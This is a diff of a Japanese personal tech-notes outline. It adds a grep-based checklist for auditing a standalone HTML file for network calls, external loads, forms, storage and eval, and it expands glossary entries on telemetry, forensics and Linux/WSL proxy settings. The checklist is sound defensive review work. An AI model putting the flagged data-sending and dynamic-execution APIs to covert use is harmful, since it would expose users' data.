+    安全性の確認:
+        HTML の安全性: #keyword:
+            1. 通信する API が無いこと:
+                grep -nE "fetch|XMLHttpRequest|WebSocket|EventSource|sendBeacon|navigator\.|Worker|importScripts"  ____.html
+            2. 外部ファイルを読み込まないこと:
+                grep -nE "src=|href=|url\(|https?://" ____.html
+                ヒットしても通信しなければ OK です。
+                const NS = 'http://www.w3.org/2000/svg' — SVG 要素を作るための名前空間の識別子です。
+                    URL の形をしていますが、createElementNS に渡す文字列であって取得先ではありません
+                url(#plotarea) — 同じファイル内の clipPath を指す参照です
+                    <script src=...> や <link href=...>、@import、Web フォントの読み込みは無く、
+                    CSS も JavaScript もすべてこの1ファイルに入っています。
+                    ネットワークを切って開いても動作は変わりません。
+            3. 送信フォームが無いこと:
+                grep -nE "<form|submit|FormData" ____.html
+            4. ファイルの読み方:
+                grep -n "FileReader\|\.text()\|files\[" ____.html
+                f.text() で読むだけです。f は <input type="file"> でユーザーが選んだファイルで、
+                内容はメモリー上の変数 table に入るだけです。
+                ブラウザーの JavaScript にはローカルファイルを勝手に開く手段が無いため、選んだファイル以外は読めません。
+            5. 保存先:
+                grep -nE "localStorage|sessionStorage|indexedDB|document\.cookie" ____.html
+            6. 動的なコード実行:
+                grep -nE "\beval\(|new Function|setTimeout\( *['\"]" ____.html
+            最も簡単な確認:
+                ブラウザーの開発者ツールを開き、Network タブを表示した状態でファイルを読み込んでグラフを操作してみてください。
+                HTML 自身の読み込み以外に行が増えなければ、通信していないことが実際に確認できます。
+                ただし、タイミングによっては検出されません。
     ネットワーク分離: #keyword: ネットワーク分離, network segmentation, ネットワーク ゾーニング
         図: |
             [インターネット]
@@ -3598,8 +3870,6 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
         flooding: MAC アドレステーブルに MAC アドレスを入れるために、すべての（ハブの）ポートから送信します
         #ref: https://milestone-of-se.nesuke.com/nw-basic/ethernet/flooding-and-broadcast/
     DNS: #search:  #// Domain Name Service
-    Entra ID: #keyword: Microsoft Entra ID  #ref: https://learn.microsoft.com/ja-jp/entra/fundamentals/whatis
-        クラウドとオンプレミス全体のすべてのアプリに対する ID のサービス
     flooding: #keyword:
         #search: broadcast
     FQDN: #keyword: FQDN,  www.(sub.)example.com  Fully Qualified Domain Name：完全修飾ドメイン名  インターネット ホスト名  #ref: ${programming}/HTML ブラウザ/URL.svg#url
@@ -3776,14 +4046,21 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
     セッションID: #search: アクセス トークン
         セッション ベース の認証:
             クッキーを使います  #search: Cookie
+    テレメトリー:  #// 監視データ
+        「遠隔測定」の意味で、IT分野では、システムやデバイスから収集され、別の場所(監視サーバーなど)に送られる稼働データ・ログ・メトリクスのことを指す。
+        プロセスの起動ログ、ネットワーク通信記録、レジストリ変更、ファイルアクセスなど、システムの動作を継続的に記録したデータ全般が該当する
+        コードではなく動きから事実を説明するために本番環境でも使えるが、開発環境でコードをデバッグするほうが解決までの効率は高い
+        手順は、コード読み→再現不能→テレメトリ収集→トランザクションログの不整合という間接証拠→チェックポイント処理という仕組みへの仮説→専門家との計装によるログ取得→決定的証拠の捕捉
     トークン: #search: アクセス トークン
     トポロジー, topology: #// ネットワークの形態。またはネットワークそのもの
     パケット: #keyword: packet,  Network packet
         _: NIC から見た 1回の送信または受信のかたまり。
         関連:
             フレーム:  #search: Network frame
-    フォレンジック: #keyword: forensics
+    フォレンジック: #keyword: forensics  #// 法的に証拠として使えるレベル
         デジタル フォレンジック: 証拠。IT機器の中に残された証拠を調査・解析すること。
+            フォレンジックは、元々「法廷の」「科学捜査の」という意味。
+            「証拠として使えるレベルで事後調査する」というニュアンス
             証拠保全, 解析（整理）, 分析（証拠）, 報告
             #ref: https://www.ines-solutions.com/industry/a265
         元の意味: 法廷の, 法医学の, 法的に有効な
@@ -3796,6 +4073,7 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
     プロキシー: #keyword: proxy
         手順:
             設定 >> proxy 環境変数:  #search: Linux HTTP_PROXY
+            プロキシーを明示的に指定してアクセスします:  #search: curl -x
             プロキシーが必要か不要かを判定します: #keyword: proxy requested
                 (Liuux):
                     curl -v --noproxy '*' https://example.com
@@ -3807,33 +4085,65 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
         構成:
             proxy 環境変数:  #keyword: Linux HTTP_PROXY, proxy, プロキシ環境にいる場合
                 プロキシー:  #search: proxy
-                プロキシ関連の環境変数を設定します:  #keyword: Linux proxy, bash proxy
-                    Ubuntu:  #search: Ubuntu Linux proxy
-                        環境変数を設定します:
-                            ユーザーに設定する場合:
-                                (bash):
-                                    nano  ~/.bashrc  : |  #// 最も下へ追記  #search: __Company__ Ubuntu
-                                        export  http_proxy="http://____"
-                                        export  https_proxy="http://____"
-                                        export  no_proxy="127.0.0.1, localhost"
-                                        export  ftp_proxy="http://____"
-                                    #ref: https://code.visualstudio.com/docs/setup/network
-                            OS に設定する場合:
-                                (bash):
-                                    cat <<_HERE_DOCUMENT | sudo tee /etc/profile > /dev/null
-                                    export http_proxy=http://__Proxy__:8080/
-                                    export https_proxy=http://__Proxy__:8080/
-                                    export no_proxy=localhost,127.0.0.1
-                                    export ftp_proxy=http://__Proxy__:8080/
-                                    _HERE_DOCUMENT
-                                #// インデントを削除して実行してください
-                        設定をすぐに有効にします:
-                            (bash$):
-                                source ~/.bashrc
-                        sudo したときにも環境変数の値を継承させるように設定します:
-                            #search: Ubuntu env_keep
-                    CentOS:  #search: CentOS7 Linux proxy
-                環境変数一覧:  #glossary: Linux
+                設定 >> プロキシ関連の環境変数を設定します:  #keyword: Linux proxy, bash proxy
+                    （資料）:  #ref: ${typrm_files}/ref/Network/Bash_startup_files_for_environment_variables.html
+                    ~/.bashrc, /etc/profile:
+                        Ubuntu:  #search: Ubuntu Linux proxy
+                            環境変数を設定します:
+                                ユーザーに設定する場合:
+                                    (bash):
+                                        nano  ~/.bashrc  : |  #// 最も下へ追記  #search: __Company__ Ubuntu
+                                            export  http_proxy="http://____"
+                                            export  https_proxy="http://____"
+                                            export  no_proxy="127.0.0.1, localhost"
+                                            export  ftp_proxy="http://____"
+                                        #ref: https://code.visualstudio.com/docs/setup/network
+                                OS に設定する場合:
+                                    (bash):
+                                        cat <<_HERE_DOCUMENT | sudo tee /etc/profile > /dev/null
+                                        export http_proxy=http://__Proxy__:8080/
+                                        export https_proxy=http://__Proxy__:8080/
+                                        export no_proxy=localhost,127.0.0.1
+                                        export ftp_proxy=http://__Proxy__:8080/
+                                        _HERE_DOCUMENT
+                                    #// インデントを削除して実行してください
+                            設定をすぐに有効にします:
+                                (bash$):
+                                    source ~/.bashrc
+                            sudo したときにも環境変数の値を継承させるように設定します:
+                                #search: Ubuntu env_keep
+                        CentOS:  #search: CentOS7 Linux proxy
+                    /etc/profile.d/proxy.sh:  #search: /etc/profile.d/proxy.sh
+                    Docker: #search: Docker proxy  #search: set proxy for Docker
+                    yum:
+                        sudo nano  /etc/yum.conf : #// 保存したらすぐに新しい設定の yum コマンドが使えます
+                            proxy=http://___.___.___.__:____/
+                    Windows, WSL2:  #// Windows の環境変数の値を Git bash だけでなく WSL でも使う場合
+                        WSLENV を使う場合:  #ref: ${typrm_files}/ref/Network/Bash_startup_files_for_environment_variables.html
+                            HTTP_PROXY と HTTPS_PROXY 環境変数を設定します: #keyword: Windows HTTP_PROXY,  Windows HTTPS_PROXY NO_PROXY
+                                - Windows のシステム（またはユーザー）の HTTP_PROXY と HTTPS_PROXY 環境変数に以下を設定します
+                                    http://proxy.example.com:8080
+                                - Git bash の ~/.bashrc に以下を追加します。
+                                    export   http_proxy="http://proxy.example.com:8080"
+                                    export  https_proxy="http://proxy.example.com:8080"
+                                    export  no_proxy="localhost,127.0.0.1"
+                            WSLENV 環境変数を設定します: #keyword: WSLENV
+                                Windows のシステム（またはユーザー）の WSLENV 環境変数に以下を設定します
+                                    https_proxy/u:http_proxy/u:no_proxy/u
+                        autoProxy を使う場合:  #ref: ${typrm_files}/ref/Network/Bash_startup_files_for_environment_variables.html
+                            ~/.wslconfig: |
+                                [wsl2]
+                                autoProxy=true
+                sudo したときに必要なこと: #keyword: proxy sudo  #// 通常ユーザーの http_proxy 環境変数は root ユーザーでは使われないため、どう対処するか
+                    コマンドに環境変数を指定する場合:
+                        sudo http_proxy=${http_proxy} https_proxy=${https_proxy}  __CommandLine__
+                    環境変数を継承する設定:  #search: sudoers env_keep
+                探す:  #// プロキシー サーバー のアドレスを設定している場所を探します
+                    Docker コンテナー:
+                        sudo docker inspect  __ContainerName__  |  grep  proxy
+                    iptables:
+                    ~/.bashrc, /etc/profile など:  #search: Linux proxy
+                一覧:  #// 環境変数一覧  #glossary: Linux
                     http_proxy, HTTP_PROXY:  http://proxy.____:____ （使っている人に聞く）
                         #// http://${proxy_user}:${proxy_pass}@${proxy_host}:${proxy_port}
                     https_proxy, HTTPS_PROXY: http://proxy.____:____ （使っている人に聞く）
@@ -3871,16 +4181,6 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                         対処法B:  ブレース展開を使います  #// ただし環境変数に長大なIPリストができてしまう
                             #// https://sechiro.hatenablog.com/entry/2013/08/06/no_proxy_にネットワークアドレスとかワイルドカードを
                     root ユーザーや sudo の場合:  #search: proxy sudo
-                環境変数を設定するファイル:  #search: /etc/profile.d/proxy.sh
-                sudo したとき: #keyword: proxy sudo
-                    コマンドに環境変数を指定する場合:
-                        sudo http_proxy=${http_proxy} https_proxy=${https_proxy}  __CommandLine__
-                    環境変数を継承する設定:  #search: sudoers env_keep
-                プログラム固有のプロキシ設定:
-                    Docker: #search: Docker proxy
-                    yum:
-                        sudo nano  /etc/yum.conf : #// 保存したらすぐに新しい設定の yum コマンドが使えます
-                            proxy=http://___.___.___.__:____/
             IP アドレス:  #// 外部から見える IP アドレス
                 変わるかどうか:
                     固定, 静的プロキシ: プロキシ サーバー の IP アドレス
